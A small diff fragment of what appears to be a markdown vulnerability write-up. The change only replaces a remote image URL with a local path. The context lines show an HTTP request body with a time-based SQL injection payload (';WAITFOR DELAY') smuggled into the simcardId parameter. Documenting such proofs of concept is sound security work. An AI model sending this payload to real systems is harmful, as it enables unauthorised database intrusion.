@@ -20,4 +20,4 @@ Accept-Encoding: gzip, deflate
 loginIdentifer=&simcardId=';WAITFOR DELAY '0:0:5'--
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407050910230.png)
+![img](images/F03lq202407050910230.png)
